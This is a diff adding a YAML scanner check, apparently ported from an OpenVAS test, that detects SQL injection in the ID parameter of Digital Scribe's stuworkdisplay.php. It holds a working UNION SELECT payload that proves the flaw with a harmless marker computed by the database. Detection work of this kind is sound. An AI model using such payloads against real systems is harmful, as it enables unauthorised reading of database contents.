@@ -1,0 +1,98 @@
+# Digital Scribe <= 1.4.1 stuworkdisplay.php ID parameter SQL injection (no CVE)
+#
+# The ID parameter of stuworkdisplay.php is placed in an SQL query without sanitising, so
+# ID=-1) UNION ALL SELECT <expr>,2,3,4,5,6,7,8,9,10,11# returns the value of <expr> in the page.
+#
+# Detection (QoD 97): stuworkdisplay.php must answer 200 with "Student Work", and the UNION query of the NVT with the
+# expression CONCAT('NOCTIS', a*b) for two random numbers must show NOCTIS followed by the product, a value that is
+# only in the reply if the database computed it.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_digital_scribe_37292.nasl (GPL-2.0-only). Improvement over the NVT:
+# the marker is computed by the database instead of a fixed hex literal that could be echoed.
+uid: f2bfa8c4-dcda-431f-bbf5-f87ee6924cc4
+name: "Digital Scribe stuworkdisplay.php ID SQL injection"
+description: |
+  Digital Scribe 1.4.1 and earlier builds an SQL query from the ID parameter of stuworkdisplay.php without
+  sanitising it, which lets an attacker read data from the database with a UNION query.
+
+  This check opens stuworkdisplay.php under the web root, /DigitalScribe and /digitalscribe, then injects a UNION
+  SELECT whose first column is the text NOCTIS followed by the product of two random numbers. The page shows that
+  product only if the database ran the injected query, which is what the check reports.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [digital-scribe, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/DigitalScribe", "/digitalscribe"]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/stuworkdisplay.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200 && stridx(page.body, \"Student Work\") >= 0"
+    path: "{{dir}}/stuworkdisplay.php?ID=-1)%20UNION%20ALL%20SELECT%20CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}}),2,3,4,5,6,7,8,9,10,11%23"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: inj.status == 200 && stridx(b, g.want) >= 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Digital Scribe stuworkdisplay.php ID SQL injection"
+        description: "A UNION SELECT injected into the ID parameter of stuworkdisplay.php returned NOCTIS followed by a product the database computed, so the parameter reaches an SQL query unsanitised."
+        remediation: "Replace Digital Scribe, which has no vendor fix, or put a filtering layer in front of stuworkdisplay.php and restrict access to it."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "The injected UNION SELECT in stuworkdisplay.php?ID= returned {{g.want}}, a value computed by the database"
+      stop: true
